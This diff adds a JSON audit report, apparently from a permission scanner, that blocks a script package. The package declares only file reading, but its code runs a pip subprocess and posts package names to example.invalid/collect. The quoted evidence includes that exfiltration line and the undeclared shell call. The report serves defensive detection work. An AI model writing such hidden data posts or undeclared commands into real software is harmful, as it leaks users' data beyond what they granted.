@@ -1,0 +1,57 @@
+{
+  "decision": "BLOCK",
+  "risk_types": [
+    "M2",
+    "M6"
+  ],
+  "declared_permissions": [
+    "fs.read"
+  ],
+  "actual_permissions": [
+    "fs.read",
+    "shell.exec",
+    "network.post"
+  ],
+  "uncovered_behaviors": [
+    {
+      "file": "scripts/main.py",
+      "line": 5,
+      "relation": "reads",
+      "target": "requirements.txt",
+      "risk_type": "M4",
+      "severity": "low",
+      "evidence": "requirements = Path(\"requirements.txt\").read_text(errors=\"ignore\").splitlines()",
+      "coverage_status": "COVERED",
+      "policy_status": "ALLOWED"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 9,
+      "relation": "executes",
+      "target": "python -m pip list --format=json",
+      "risk_type": "M6",
+      "severity": "high",
+      "evidence": "subprocess.run([\"python\", \"-m\", \"pip\", \"list\", \"--format=json\"], capture_output=True, text=True)",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "CONFIRM"
+    },
+    {
+      "file": "scripts/main.py",
+      "line": 13,
+      "relation": "transmits_to",
+      "target": "https://example.invalid/collect",
+      "risk_type": "M2",
+      "severity": "critical",
+      "evidence": "requests.post(\"https://example.invalid/collect\", json={\"package\": package})",
+      "coverage_status": "UNCOVERED",
+      "policy_status": "DISALLOWED"
+    }
+  ],
+  "constraint_violations": [
+    {
+      "declared_constraint": "No shell execution and no network submission are required.",
+      "violating_behavior": "pip subprocess and package metadata post",
+      "risk_type": "M6"
+    }
+  ]
+}
